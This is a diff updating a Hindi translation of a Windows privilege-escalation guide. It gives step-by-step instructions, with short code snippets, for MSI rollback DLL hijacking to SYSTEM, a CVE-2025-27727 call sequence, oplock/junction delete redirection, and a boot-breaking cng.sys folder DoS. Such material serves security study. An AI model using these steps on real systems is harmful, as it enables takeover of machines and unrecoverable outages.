+यह हमला मूल रूप से अनइंस्टॉल प्रक्रिया के दौरान वैध फ़ाइलों को दुर्भावनापूर्ण फ़ाइलों से बदलने के लिए Windows Installer की रोलबैक सुविधा का दुरुपयोग करने पर आधारित है। इसके लिए हमलावर को एक **दुर्भावनापूर्ण MSI इंस्टॉलर** बनाना होगा, जिसका उपयोग `C:\Config.Msi` फ़ोल्डर को हाइजैक करने के लिए किया जाएगा, जिसका उपयोग बाद में Windows Installer अन्य MSI पैकेजों को अनइंस्टॉल करते समय रोलबैक फ़ाइलें संग्रहीत करने के लिए करेगा; इन रोलबैक फ़ाइलों में दुर्भावनापूर्ण पेलोड शामिल करने के लिए बदलाव किया गया होगा।
 
-### Windows Installer COM cleanup-path injection (CVE-2025-27727)
+### <span class="translation-source-anchor" id="windows-installer-com-cleanup-path-injection-cve-2025-27727"></span>Windows Installer COM क्लीनअप-पाथ इंजेक्शन (CVE-2025-27727)
 
-कम privilege वाला client `CMsiConfigurationManager` COM object (CLSID/IID `{000C101C-0000-0000-C000-000000000046}`) के ज़रिए SYSTEM `msiexec.exe` service तक पहुँच सकता है। Reverse engineering में संबंधित `IMsiServer` calls की पहचान vtable offset `0xA0` पर `MsiBeginTransactionW`, `0xC8` पर `SetEEUIDirectoryAndFilter`, और `0x50` पर `CleanupTempPackages` के रूप में हुई। ये नाम और offsets reverse-engineered हैं और अलग-अलग builds में बदल सकते हैं।<sup>[[41]](#references)</sup>
+कम विशेषाधिकार वाला क्लाइंट `CMsiConfigurationManager` COM ऑब्जेक्ट (CLSID/IID `{000C101C-0000-0000-C000-000000000046}`) के ज़रिए SYSTEM `msiexec.exe` सेवा तक पहुँच सकता है। रिवर्स इंजीनियरिंग से संबंधित `IMsiServer` कॉल की पहचान `MsiBeginTransactionW` के रूप में vtable ऑफ़सेट `0xA0` पर, `SetEEUIDirectoryAndFilter` के रूप में `0xC8` पर, और `CleanupTempPackages` के रूप में `0x50` पर हुई। ये नाम और ऑफ़सेट रिवर्स-इंजीनियरिंग से प्राप्त किए गए हैं और अलग-अलग बिल्ड में भिन्न हो सकते हैं।<sup>[[41]](#references)</sup>
 
-Non-administrator के लिए, `SetEEUIDirectoryAndFilter` केवल दिए गए path को `DELETE`, `FILE_FLAG_BACKUP_SEMANTICS`, और `FILE_FLAG_OPEN_REPARSE_POINT` के साथ open करते समय caller की impersonation करता है। इससे साबित होता है कि caller directory delete कर सकता है और reparse point को follow होने से रोका जाता है, लेकिन यह जाँचे गए file object को बाद की cleanup से bind **नहीं** करता और न ही यह साबित करता है कि Windows Installer ने उसे बनाया था।<sup>[[41]](#references)</sup>
+गैर-प्रशासक के मामले में, `SetEEUIDirectoryAndFilter` दिए गए पथ को `DELETE`, `FILE_FLAG_BACKUP_SEMANTICS`, और `FILE_FLAG_OPEN_REPARSE_POINT` के साथ खोलते समय ही कॉलर का प्रतिरूपण करता है। इससे साबित होता है कि कॉलर फ़ोल्डर को मिटा सकता है और रि-पार्स पॉइंट का अनुसरण करने से बचता है, लेकिन यह **न तो** जाँचे गए फ़ाइल ऑब्जेक्ट को बाद के क्लीनअप से जोड़ता है, न ही यह साबित करता है कि उसे Windows Installer ने बनाया था।<sup>[[41]](#references)</sup>
 
-`MsiBeginTransactionW` के बाद, `SetEEUIDirectoryAndFilter` caller के filter argument की परवाह किए बिना path को folder के रूप में schedule करता है। Service `HKLM\Software\Microsoft\Windows\CurrentVersion\Installer\TempPackages` के अंतर्गत एक named `REG_DWORD` value लिखती है: value name caller-controlled path होता है और data `0x00000002` folder flag होता है। इसके बाद `CleanupTempPackages(NULL, FALSE)` सीधे cleanup शुरू करता है। इसका elevated worker registry values enumerate करता है और folder entries को path provenance जाँचे बिना recursive `FDeleteFolder` को देता है। यदि सामान्य removal विफल हो, तो code `LockdownPath` भी call करता है, file attributes clear करता है, और फिर से प्रयास करता है।<sup>[[41]](#references)</sup>
+`MsiBeginTransactionW` के बाद, `SetEEUIDirectoryAndFilter` कॉलर के फ़िल्टर आर्ग्युमेंट की परवाह किए बिना पथ को फ़ोल्डर के रूप में शेड्यूल करता है। सेवा `HKLM\Software\Microsoft\Windows\CurrentVersion\Installer\TempPackages` के अंतर्गत एक नामित `REG_DWORD` मान लिखती है: मान का नाम कॉलर-नियंत्रित पथ होता है और डेटा `0x00000002` फ़ोल्डर फ़्लैग होता है। इसके बाद `CleanupTempPackages(NULL, FALSE)` सीधे क्लीनअप में प्रवेश करता है। इसका उच्च विशेषाधिकार वाला वर्कर रजिस्ट्री मानों की गणना करता है और पथ के स्रोत की जाँच किए बिना फ़ोल्डर प्रविष्टियों को रिकर्सिव `FDeleteFolder` को सौंपता है। यदि सामान्य रूप से हटाना विफल हो जाए, तो कोड `LockdownPath` भी कॉल करता है, फ़ाइल विशेषताएँ साफ़ करता है और फिर से प्रयास करता है।<sup>[[41]](#references)</sup>
 
-`msi.dll` से निकाला गया न्यूनतम call sequence यह है:<sup>[[41]](#references)</sup>
+`msi.dll` से प्राप्त न्यूनतम कॉल क्रम यह है:<sup>[[41]](#references)</sup>
 
 ```c
 CreateDirectoryW(L"C:\\Config.Msi", NULL);
@@ -2342,121 +2345,121 @@ server->SetEEUIDirectoryAndFilter(L"C:\\Config.Msi", 0);
 server->CleanupTempPackages(NULL, FALSE);
 ```
 
-उपयोगी primitive junction redirect के बजाय path reuse है। हमलावर द्वारा बनाया गया `C:\Config.Msi` register करें, उसे हटाएँ, और Windows Installer को बाद में उसी pathname पर protected rollback data के साथ उसे फिर से बनाने दें। Cleanup, पुराने `TempPackages` नाम पर भरोसा करके, नई directory को SYSTEM के रूप में delete कर देता है। यह `FILE_FLAG_OPEN_REPARSE_POINT` और redirection-trust mitigation से बनाई गई सुरक्षा-सीमा को bypass करता है, क्योंकि इसमें किसी reparse point की ज़रूरत नहीं होती।<sup>[[41]](#references)</sup>
+उपयोगी प्रिमिटिव जंक्शन रीडायरेक्ट नहीं, बल्कि पथ का पुनः उपयोग है। हमलावर द्वारा बनाया गया `C:\Config.Msi` रजिस्टर करें, उसे हटाएँ और Windows Installer को बाद में उसी पाथनेम पर संरक्षित रोलबैक डेटा के साथ उसे फिर से बनाने दें। क्लीनअप पुराने `TempPackages` नाम पर भरोसा करता है और नई डायरेक्टरी को SYSTEM के रूप में हटा देता है। इससे `FILE_FLAG_OPEN_REPARSE_POINT` से निर्धारित सुरक्षा सीमा और रीडायरेक्शन-ट्रस्ट शमन निष्प्रभावी हो जाते हैं, क्योंकि किसी रि-पार्स पॉइंट की आवश्यकता नहीं होती।<sup>[[41]](#references)</sup>
 
-यह deletion primitive नीचे दी गई rollback chain में काम आता है: अलग `Installer\Folders` record को बनाए रखें, protected `C:\Config.Msi` को delete करें, उसे NULL DACL के साथ फिर बनाएँ, और installer द्वारा DACL को सुरक्षित करने से पहले `WRITE_DAC` वाला handle प्राप्त करके रखें। पहले से खुला handle `NtSetSecurityObject` के साथ permissive DACL बहाल कर सकता है, जिसके बाद rollback फिर शुरू होने से पहले बनाई गई `.rbs` को बदला जा सकता है।<sup>[[41]](#references)</sup>
+हटाने का यह प्रिमिटिव नीचे दी गई रोलबैक शृंखला के अनुकूल है: अलग `Installer\Folders` रिकॉर्ड को सुरक्षित रखें, संरक्षित `C:\Config.Msi` को हटाएँ, उसे NULL DACL के साथ फिर बनाएँ और इंस्टॉलर द्वारा DACL को सख़्त किए जाने से पहले `WRITE_DAC` की अनुमति वाला हैंडल बनाए रखें। पहले से खोला गया हैंडल `NtSetSecurityObject` के साथ उदार DACL बहाल कर सकता है; इसके बाद रोलबैक फिर शुरू होने से पहले जनरेट हुई `.rbs` को बदला जा सकता है।<sup>[[41]](#references)</sup>
 
-Microsoft ने इस path को ठीक करने के लिए, नया feature gate सक्षम होने पर `CMsiTransaction::SetEEUIDirectoryAndFilter` को `ScheduleFileOrFolderDelete` call करने से रोक दिया। COM call अब भी सफलता लौटा सकता है, लेकिन वह हमलावर-नियंत्रित path को `TempPackages` में नहीं रखता। method के सफल return को patch का परीक्षण मानने के बजाय April 2025 Windows security updates लागू करें।<sup>[[41]](#references)[[42]](#references)</sup>
+Microsoft ने नए फ़ीचर गेट के सक्षम होने पर `CMsiTransaction::SetEEUIDirectoryAndFilter` को `ScheduleFileOrFolderDelete` कॉल करने से रोककर इस पथ को ठीक किया। COM कॉल अब भी सफलता लौटा सकती है, लेकिन अब हमलावर-नियंत्रित पथ को `TempPackages` में नहीं डालती। किसी मेथड का सफलतापूर्वक लौटना पैच की जाँच मानने के बजाय अप्रैल 2025 के Windows सुरक्षा अपडेट लागू करें।<sup>[[41]](#references)[[42]](#references)</sup>
 
-संक्षेप में technique इस प्रकार है:
+संक्षेप में, तकनीक इस प्रकार है:
 
-1. **Stage 1 – Hijack की तैयारी (`C:\Config.Msi` को खाली छोड़ें)**
+1. **चरण 1 – हाइजैक की तैयारी ( `C:\Config.Msi` को खाली रखें)**
 
-- Step 1: MSI install करें
-    - ऐसा `.msi` बनाएँ जो किसी writable folder (`TARGETDIR`) में एक harmless file (जैसे `dummy.txt`) install करे।
-    - Installer को **"UAC Compliant"** के रूप में चिह्नित करें, ताकि **non-admin user** इसे चला सके।
-    - Install के बाद file का **handle** खुला रखें।
+- चरण 1: MSI इंस्टॉल करें
+    - एक `.msi` बनाएँ जो किसी लिखने योग्य फ़ोल्डर (`TARGETDIR`) में एक हानिरहित फ़ाइल (जैसे, `dummy.txt`) इंस्टॉल करे।
+    - इंस्टॉलर को **"UAC अनुपालनकर्ता"** के रूप में चिह्नित करें, ताकि **गैर-व्यवस्थापक उपयोगकर्ता** इसे चला सके।
+    - इंस्टॉल के बाद फ़ाइल का एक **हैंडल** खुला रखें।
 
-- Step 2: Uninstall शुरू करें
-    - उसी `.msi` को uninstall करें।
-    - Uninstall process files को `C:\Config.Msi` में ले जाना और उनका नाम बदलकर `.rbf` files (rollback backups) रखना शुरू करता है।
-    - File के खुले handle को `GetFinalPathNameByHandle` के ज़रिए **poll करें**, ताकि पता चले कि file कब `C:\Config.Msi\<random>.rbf` बनती है।
+- चरण 2: अनइंस्टॉल शुरू करें
+    - उसी `.msi` को अनइंस्टॉल करें।
+    - अनइंस्टॉल प्रक्रिया फ़ाइलों को `C:\Config.Msi` में ले जाना और उनका नाम बदलकर `.rbf` फ़ाइलें (रोलबैक बैकअप) करना शुरू करती है।
+    - `GetFinalPathNameByHandle` का उपयोग करके **खुले फ़ाइल हैंडल की जाँच करते रहें** , ताकि पता चल सके कि फ़ाइल कब `C:\Config.Msi\<random>.rbf` बनती है।
 
-- Step 3: Custom syncing
-    - `.msi` में एक **custom uninstall action (`SyncOnRbfWritten`)** शामिल है, जो:
-        - `.rbf` लिखे जाने पर signal देता है।
-        - फिर uninstall जारी रखने से पहले एक दूसरे event का **इंतज़ार करता है**।
+- चरण 3: कस्टम सिंकिंग
+    - `.msi` में एक **कस्टम अनइंस्टॉल कार्रवाई (`SyncOnRbfWritten`)** शामिल है, जो:
+        - `.rbf` लिखे जाने पर संकेत देती है।
+        - फिर अनइंस्टॉल जारी रखने से पहले किसी अन्य इवेंट का **इंतज़ार करती है**।
 
-- Step 4: `.rbf` को delete होने से रोकें
-    - Signal मिलने पर, `.rbf` file को `FILE_SHARE_DELETE` के बिना **open करें** — इससे वह **delete नहीं हो पाएगी**।
-    - फिर uninstall पूरा होने देने के लिए वापस **signal दें**।
-    - Windows Installer `.rbf` को delete नहीं कर पाता, और क्योंकि वह सभी contents delete नहीं कर सकता, इसलिए **`C:\Config.Msi` हटाया नहीं जाता**।
+- चरण 4: `.rbf` को हटने से रोकें
+    - संकेत मिलने पर, `FILE_SHARE_DELETE` के बिना **`.rbf` फ़ाइल खोलें**—इससे **उसे हटाया नहीं जा सकेगा**।
+    - फिर **वापस संकेत भेजें** , ताकि अनइंस्टॉल पूरा हो सके।
+    - Windows Installer `.rbf` को हटाने में विफल रहता है, और चूँकि वह सारी सामग्री नहीं हटा पाता, इसलिए **`C:\Config.Msi` हटाया नहीं जाता**।
 
-- Step 5: `.rbf` को मैन्युअल रूप से delete करें
-    - आप (हमलावर) `.rbf` file को मैन्युअल रूप से delete करें।
-    - अब **`C:\Config.Msi` खाली है** और hijack के लिए तैयार है।
+- चरण 5: `.rbf` को मैन्युअल रूप से हटाएँ
+    - आप (हमलावर) `.rbf` फ़ाइल को मैन्युअल रूप से हटाते हैं।
+    - अब **`C:\Config.Msi` खाली है**, और हाइजैक किए जाने के लिए तैयार है।
 
-> इस बिंदु पर, `C:\Config.Msi` को delete करने के लिए **SYSTEM-level arbitrary folder delete vulnerability trigger करें**।
+> इस बिंदु पर, **SYSTEM-स्तर की मनमाने फ़ोल्डर को हटाने वाली भेद्यता सक्रिय करें** , ताकि `C:\Config.Msi` हटाया जा सके।
 
-2. **Stage 2 – Rollback scripts को malicious scripts से बदलना**
+2. **चरण 2 – रोलबैक स्क्रिप्ट को दुर्भावनापूर्ण स्क्रिप्ट से बदलना**
 
-- Step 6: कमजोर ACLs के साथ `C:\Config.Msi` फिर बनाएँ
-    - `C:\Config.Msi` folder को खुद फिर बनाएँ।
-    - **कमज़ोर DACLs** (जैसे Everyone:F) सेट करें और `WRITE_DAC` वाला **handle खुला रखें**।
+- चरण 6: कमज़ोर ACL के साथ `C:\Config.Msi` फिर से बनाएँ
+    - `C:\Config.Msi` फ़ोल्डर को स्वयं फिर से बनाएँ।
+    - **कमज़ोर DACL** सेट करें (जैसे, Everyone:F), और `WRITE_DAC` के साथ **एक हैंडल खुला रखें**।
 
-- Step 7: एक और install चलाएँ
-    - `.msi` को फिर install करें, इन मानों के साथ:
-        - `TARGETDIR`: Writable location।
-        - `ERROROUT`: एक variable जो जबरन failure trigger करता है।
-    - इस install का उपयोग फिर से **rollback** trigger करने के लिए होगा, जो `.rbs` और `.rbf` पढ़ता है।
+- चरण 7: एक और इंस्टॉल चलाएँ
+    - `.msi` को फिर से इंस्टॉल करें, इन विकल्पों के साथ:
+        - `TARGETDIR`: लिखने योग्य स्थान।
+        - `ERROROUT`: ऐसा वेरिएबल जो ज़बरन विफलता उत्पन्न करता है।
+    - इस इंस्टॉल का उपयोग फिर से **रोलबैक** ट्रिगर करने के लिए किया जाएगा, जो `.rbs` और `.rbf` पढ़ता है।
 
-- Step 8: `.rbs` पर नज़र रखें
-    - `C:\Config.Msi` को monitor करने के लिए `ReadDirectoryChangesW` का उपयोग करें, जब तक कोई नई `.rbs` दिखाई न दे।
-    - उसका filename दर्ज करें।
+- चरण 8: `.rbs` की निगरानी करें
+    - `C:\Config.Msi` की निगरानी करने के लिए `ReadDirectoryChangesW` का उपयोग करें, जब तक कि कोई नई `.rbs` फ़ाइल दिखाई न दे।
+    - उसका फ़ाइल नाम कैप्चर करें।
 
-- Step 9: Rollback से पहले sync करें
-    - `.msi` में एक **custom install action (`SyncBeforeRollback`)** शामिल है, जो:
-        - `.rbs` बनने पर एक event signal करता है।
-        - फिर जारी रखने से पहले **इंतज़ार करता है**।
+- चरण 9: रोलबैक से पहले सिंक करें
+    - `.msi` में एक **कस्टम इंस्टॉल कार्रवाई (`SyncBeforeRollback`)** शामिल है, जो:
+        - `.rbs` बनने पर एक इवेंट सिग्नल करती है।
+        - फिर आगे बढ़ने से पहले **इंतज़ार करती है**।
 
-- Step 10: कमज़ोर ACL फिर लागू करें
-    - `.rbs created` event मिलने के बाद:
-        - Windows Installer, `C:\Config.Msi` पर **मज़बूत ACLs फिर लागू करता है**।
-        - लेकिन चूँकि आपके पास अब भी `WRITE_DAC` वाला handle है, आप **कमज़ोर ACLs फिर लागू कर सकते हैं**।
+- चरण 10: कमज़ोर ACL फिर से लागू करें
+    - `.rbs created` का इवेंट मिलने के बाद:
+        - Windows Installer `C:\Config.Msi` पर **मज़बूत ACL फिर से लागू करता है**।
+        - लेकिन चूँकि आपके पास अभी भी `WRITE_DAC` वाला हैंडल है, इसलिए आप **कमज़ोर ACL फिर से लागू कर सकते हैं**।
 
-> ACLs **केवल handle खुलने पर लागू होते हैं**, इसलिए आप अब भी folder में लिख सकते हैं।
+> ACL **केवल हैंडल खुलने पर लागू होते हैं**, इसलिए आप अब भी फ़ोल्डर में लिख सकते हैं।
 
-- Step 11: नकली `.rbs` और `.rbf` डालें
-    - `.rbs` file को एक **नकली rollback script** से overwrite करें, जो Windows को यह निर्देश देती है:
-        - आपकी `.rbf` file (malicious DLL) को किसी **privileged location** (जैसे `C:\Program Files\Common Files\microsoft shared\ink\HID.DLL`) में restore करे।
-    - SYSTEM-level का **malicious payload DLL** रखने वाली नकली `.rbf` डालें।
+- चरण 11: नकली `.rbs` और `.rbf` रखें
+    - `.rbs` फ़ाइल को एक **नकली रोलबैक स्क्रिप्ट** से ओवरराइट करें, जो Windows को यह निर्देश देती है:
+        - अपनी `.rbf` फ़ाइल (दुर्भावनापूर्ण DLL) को एक **विशेषाधिकार-प्राप्त स्थान** में पुनर्स्थापित करें (जैसे, `C:\Program Files\Common Files\microsoft shared\ink\HID.DLL`)।
+    - अपनी नकली `.rbf` फ़ाइल रखें, जिसमें **SYSTEM स्तर का दुर्भावनापूर्ण पेलोड DLL** हो।
 
-- Step 12: Rollback trigger करें
-    - Installer को फिर शुरू करने के लिए sync event signal करें।
-    - एक **type 19 custom action (`ErrorOut`)** को तय बिंदु पर install को **जानबूझकर fail** करने के लिए configure किया गया है।
-    - इससे **rollback शुरू होता है**।
+- चरण 12: रोलबैक ट्रिगर करें
+    - सिंक इवेंट सिग्नल करें, ताकि इंस्टॉलर फिर से काम शुरू करे।
+    - एक **टाइप 19 कस्टम ऐक्शन (`ErrorOut`)** को किसी ज्ञात बिंदु पर **जानबूझकर इंस्टॉल विफल करने** के लिए कॉन्फ़िगर किया जाता है।
+    - इससे **रोलबैक शुरू होता है**।
 
-- Step 13: SYSTEM आपका DLL install करता है
+- चरण 13: SYSTEM आपका DLL इंस्टॉल करता है
     - Windows Installer:
-        - आपकी malicious `.rbs` पढ़ता है।
-        - आपकी `.rbf` DLL को target location पर copy करता है।
-    - अब आपका **malicious DLL, SYSTEM द्वारा load किए जाने वाले path में** मौजूद है।
+        - आपकी दुर्भावनापूर्ण `.rbs` फ़ाइल पढ़ता है।
+        - आपके `.rbf` DLL को लक्षित स्थान पर कॉपी करता है।
+    - अब आपका **दुर्भावनापूर्ण DLL, SYSTEM द्वारा लोड किए जाने वाले पथ में** मौजूद है।
 
-- अंतिम चरण: SYSTEM code चलाएँ
-    - एक trusted **auto-elevated binary** (जैसे `osk.exe`) चलाएँ, जो hijack किए गए DLL को load करती है।
-    - **Boom**: आपका code **SYSTEM के रूप में execute होता है**।
+- अंतिम चरण: SYSTEM कोड निष्पादित करें
+    - एक विश्वसनीय **ऑटो-एलिवेटेड बाइनरी** (जैसे, `osk.exe`) चलाएँ, जो आपके हाईजैक किए गए DLL को लोड करती है।
+    - **धमाका**: आपका कोड **SYSTEM के रूप में** निष्पादित होता है।
 
 
-### Arbitrary File Delete/Move/Rename से SYSTEM EoP तक
+### <span class="translation-source-anchor" id="from-arbitrary-file-deletemoverename-to-system-eop"></span>मनमानी फ़ाइल हटाने/स्थानांतरित करने/नाम बदलने से SYSTEM EoP तक
 
-मुख्य MSI rollback technique (पिछली technique) मानती है कि आप पूरा **folder** (जैसे `C:\Config.Msi`) delete कर सकते हैं। लेकिन क्या हो अगर आपकी vulnerability केवल **arbitrary file deletion** की अनुमति देती हो?
+मुख्य MSI रोलबैक तकनीक (पिछली वाली) मानती है कि आप **पूरा फ़ोल्डर** (जैसे, `C:\Config.Msi`) हटा सकते हैं। लेकिन क्या होगा अगर आपकी भेद्यता केवल **मनमानी फ़ाइलों को हटाने** की अनुमति देती है?
 
-आप **NTFS internals** का exploit कर सकते हैं: हर folder में एक hidden alternate data stream होती है, जिसे कहते हैं:
+आप **NTFS के आंतरिक तंत्र** का फायदा उठा सकते हैं: हर फ़ोल्डर में एक छुपी हुई वैकल्पिक डेटा स्ट्रीम होती है, जिसे कहते हैं:
 
 ```
 C:\SomeFolder::$INDEX_ALLOCATION
 ```
 
-यह stream फ़ोल्डर का **index metadata** संग्रहीत करता है।
+यह स्ट्रीम फ़ोल्डर का **इंडेक्स मेटाडेटा** संग्रहीत करती है।
 
-इसलिए, यदि आप फ़ोल्डर की `::$INDEX_ALLOCATION` stream **delete** करते हैं, तो NTFS फ़ाइल सिस्टम से **पूरा फ़ोल्डर हटा देता है**।
+इसलिए, यदि आप किसी फ़ोल्डर की **`::$INDEX_ALLOCATION` स्ट्रीम हटाते हैं** , तो NTFS फ़ाइल सिस्टम से **पूरा फ़ोल्डर हटा देता है**।
 
-आप यह standard file deletion APIs का उपयोग करके कर सकते हैं, जैसे:
+आप यह मानक फ़ाइल हटाने वाले API का उपयोग करके कर सकते हैं, जैसे:
 ```c
 DeleteFileW(L"C:\\Config.Msi::$INDEX_ALLOCATION");
 ```
 
-> भले ही आप *file* delete API को call कर रहे हों, यह **खुद folder को delete करता है**।
+> भले ही आप *फ़ाइल* हटाने वाला API कॉल कर रहे हों, यह **फ़ोल्डर को ही हटा देता है**।
 
-### Folder Contents Delete से SYSTEM EoP तक
-क्या हो अगर आपका primitive आपको arbitrary files/folders delete करने की अनुमति न दे, लेकिन **attacker-controlled folder के *contents* delete करने की अनुमति देता हो**?
+### <span class="translation-source-anchor" id="from-folder-contents-delete-to-system-eop"></span>फ़ोल्डर की सामग्री हटाने से SYSTEM EoP तक
+क्या होगा अगर आपका प्रिमिटिव आपको मनमानी फ़ाइलें/फ़ोल्डर हटाने की अनुमति न देता हो, लेकिन **हमलावर के नियंत्रण वाले फ़ोल्डर की *सामग्री* हटाने की अनुमति देता हो**?
 
-1. Step 1: एक bait folder और file सेटअप करें
-- बनाएं: `C:\temp\folder1`
+1. चरण 1: एक चारा फ़ोल्डर और फ़ाइल सेट अप करें
+- बनाएँ: `C:\temp\folder1`
 - इसके अंदर: `C:\temp\folder1\file1.txt`
 
-2. Step 2: `file1.txt` पर एक **oplock** लगाएं
-- जब कोई privileged process `file1.txt` को delete करने की कोशिश करता है, तो oplock **execution को pause करता है**।
+2. चरण 2: `file1.txt` पर **oplock** लगाएँ
+- जब कोई विशेषाधिकार प्राप्त प्रक्रिया `file1.txt` हटाने की कोशिश करती है, तो oplock **निष्पादन को रोक देता है**।
 
 ```c
 // pseudo-code
@@ -2464,84 +2467,84 @@ RequestOplock("C:\\temp\\folder1\\file1.txt");
 WaitForDeleteToTriggerOplock();
 ```
 
-3. चरण 3: SYSTEM process को ट्रिगर करें (जैसे, `SilentCleanup`)
-- यह process folders (जैसे, `%TEMP%`) को scan करता है और उनकी सामग्री delete करने की कोशिश करता है।
-- जब यह `file1.txt` तक पहुँचता है, तो **oplock ट्रिगर होता है** और control आपके callback को सौंप देता है।
+3. चरण 3: SYSTEM प्रक्रिया को ट्रिगर करें (जैसे, `SilentCleanup`)
+- यह प्रक्रिया फ़ोल्डरों (जैसे, `%TEMP%`) को स्कैन करती है और उनकी सामग्री मिटाने की कोशिश करती है।
+- जब यह `file1.txt` तक पहुँचती है, तो **oplock सक्रिय हो जाता है** और नियंत्रण आपके कॉलबैक को सौंप देता है।
 
-4. चरण 4: oplock callback के अंदर – deletion को redirect करें
+4. चरण 4: Oplock कॉलबैक के भीतर — हटाने की कार्रवाई को दूसरी ओर मोड़ें
 
-- विकल्प A: `file1.txt` को कहीं और move करें
-    - इससे oplock को तोड़े बिना `folder1` खाली हो जाता है।
-    - `file1.txt` को सीधे delete न करें — इससे oplock समय से पहले release हो जाएगा।
+- विकल्प A: `file1.txt` को कहीं और ले जाएँ
+    - इससे `folder1` खाली हो जाता है, बिना oplock को तोड़े।
+    - `file1.txt` को सीधे न मिटाएँ — इससे oplock समय से पहले रिलीज़ हो जाएगा।
 
-- विकल्प B: `folder1` को **junction** में बदलें:
+- विकल्प B: `folder1` को **जंक्शन** में बदलें:
 
 ```bash
 # folder1 is now a junction to \RPC Control (non-filesystem namespace)
 mklink /J C:\temp\folder1 \\?\GLOBALROOT\RPC Control
 ```
 
-- विकल्प C: `\RPC Control` में एक **symlink** बनाएँ:
+- विकल्प C: `\RPC Control` में एक **सिमलिंक** बनाएँ:
 ```bash
 # Make file1.txt point to a sensitive folder stream
 CreateSymlink("\\RPC Control\\file1.txt", "C:\\Config.Msi::$INDEX_ALLOCATION")
 ```
 
-> यह उस NTFS आंतरिक stream को निशाना बनाता है जिसमें folder metadata संग्रहीत होता है — इसे हटाने से folder हट जाता है।
+> यह NTFS की उस आंतरिक स्ट्रीम को लक्षित करता है जो फ़ोल्डर का मेटाडेटा संग्रहीत करती है — इसे मिटाने से फ़ोल्डर मिट जाता है।
 
-5. चरण 5: oplock रिलीज़ करें
-- SYSTEM process जारी रहता है और `file1.txt` को हटाने की कोशिश करता है।
-- लेकिन अब, junction + symlink के कारण, यह वास्तव में हटाता है:
+5. चरण 5: Oplock रिलीज़ करें
+- SYSTEM प्रक्रिया जारी रहती है और `file1.txt` को मिटाने की कोशिश करती है।
+- लेकिन अब, जंक्शन + सिमलिंक के कारण, यह वास्तव में इसे मिटा रही है:
 ```
 C:\Config.Msi::$INDEX_ALLOCATION
 ```
 
-**परिणाम**: `C:\Config.Msi` को SYSTEM द्वारा हटा दिया जाता है।
+**परिणाम**: SYSTEM द्वारा `C:\Config.Msi` मिटा दिया जाता है।
 
-### Arbitrary Folder Create से Permanent DoS तक
+### <span class="translation-source-anchor" id="from-arbitrary-folder-create-to-permanent-dos"></span>मनमाना फ़ोल्डर बनाने से लेकर स्थायी DoS तक
 
-ऐसे primitive का exploit करें जो आपको **SYSTEM/admin के रूप में कोई भी folder बनाने** देता है — भले ही **आप files न लिख सकें** या **कमज़ोर permissions सेट न कर सकें**।
+ऐसी प्रिमिटिव का फ़ायदा उठाएँ जो आपको **SYSTEM/admin के रूप में कोई भी फ़ोल्डर बनाने** देती है — भले ही **आप फ़ाइलें लिख न सकें** या **कमज़ोर अनुमतियाँ सेट न कर सकें**।
 
-**critical Windows driver** के नाम वाला एक **folder** (file नहीं) बनाएँ, उदाहरण के लिए:
+किसी **महत्वपूर्ण Windows ड्राइवर** के नाम से एक **फ़ोल्डर** बनाएँ (फ़ाइल नहीं), जैसे:
 ```
 C:\Windows\System32\cng.sys
 ```
 
-- यह path सामान्यतः `cng.sys` kernel-mode driver से संबंधित होता है।
-- अगर आप इसे **पहले से एक folder के रूप में बना देते हैं**, तो Windows boot के दौरान वास्तविक driver लोड नहीं कर पाता।
-- इसके बाद, Windows boot के दौरान `cng.sys` लोड करने की कोशिश करता है।
-- उसे folder दिखाई देता है, **वह वास्तविक driver को resolve नहीं कर पाता**, और **boot क्रैश हो जाता है या रुक जाता है**।
-- **कोई fallback नहीं होता**, और बाहरी हस्तक्षेप (जैसे boot repair या disk access) के बिना **कोई recovery नहीं होती**।
+- यह पथ सामान्यतः `cng.sys` कर्नेल-मोड ड्राइवर से संबंधित होता है।
+- यदि आप इसे पहले से **फ़ोल्डर के रूप में बना देते हैं**, तो Windows बूट के समय वास्तविक ड्राइवर लोड नहीं कर पाता।
+- इसके बाद, Windows बूट के दौरान `cng.sys` लोड करने की कोशिश करता है।
+- उसे फ़ोल्डर दिखता है, **वास्तविक ड्राइवर का पता लगाने में विफल रहता है**, और **क्रैश हो जाता है या बूट रुक जाता है**।
+- कोई **वैकल्पिक उपाय** नहीं है, और बाहरी हस्तक्षेप (जैसे, बूट की मरम्मत या डिस्क तक पहुँच) के बिना **पुनर्प्राप्ति संभव नहीं** है।
 
-### Privileged log/backup paths + OM symlinks से arbitrary file overwrite / boot DoS तक
+### <span class="translation-source-anchor" id="from-privileged-logbackup-paths--om-symlinks-to-arbitrary-file-overwrite--boot-dos"></span>विशेषाधिकार-युक्त लॉग/बैकअप पथ + OM सिमलिंक से मनमानी फ़ाइल ओवरराइट/बूट DoS तक
 
-जब कोई **privileged service** किसी **writable config** से पढ़े गए path पर logs/exports लिखती है, तो **Object Manager symlinks + NTFS mount points** से उस path को redirect करके privileged write को arbitrary overwrite में बदला जा सकता है (यहाँ तक कि **SeCreateSymbolicLinkPrivilege के बिना भी**)।<sup>[[15]](#references)</sup>
+जब कोई **विशेषाधिकार-युक्त सेवा** किसी **लिखने योग्य कॉन्फ़िगरेशन** से पढ़े गए पथ पर लॉग/एक्सपोर्ट लिखती है, उस पथ को **Object Manager सिमलिंक + NTFS माउंट पॉइंट** के ज़रिए दूसरी ओर मोड़ें, ताकि विशेषाधिकार-युक्त लेखन मनमाने ओवरराइट में बदल जाए (SeCreateSymbolicLinkPrivilege **के बिना** भी)।<sup>[[15]](#references)</sup>
 
 **आवश्यकताएँ**
-- Target path रखने वाला config attacker के लिए writable हो (जैसे, `%ProgramData%\...\.ini`)।
-- `\RPC Control` पर mount point और OM file symlink बनाने की क्षमता (James Forshaw [symboliclink-testing-tools](https://github.com/googleprojectzero/symboliclink-testing-tools))।<sup>[[16]](#references)[[17]](#references)</sup>
-- कोई privileged operation जो उस path पर लिखे (log, export, report)।
+- लक्ष्य पथ को संग्रहीत करने वाली कॉन्फ़िगरेशन फ़ाइल हमलावर द्वारा लिखने योग्य हो (उदा., `%ProgramData%\...\.ini`)।
+- `\RPC Control` पर माउंट पॉइंट और OM फ़ाइल सिमलिंक बनाने की क्षमता (James Forshaw के [symboliclink-testing-tools](https://github.com/googleprojectzero/symboliclink-testing-tools))।<sup>[[16]](#references)[[17]](#references)</sup>
+- एक विशेषाधिकार प्राप्त ऑपरेशन जो उस पथ पर लिखता हो (लॉग, एक्सपोर्ट, रिपोर्ट)।
 
-**उदाहरण chain**
-1. Config पढ़कर privileged log destination पता करें, जैसे `C:\ProgramData\ICONICS\IcoSetup64.ini` में `SMSLogFile=C:\users\iconics_user\AppData\Local\Temp\logs\log.txt`।
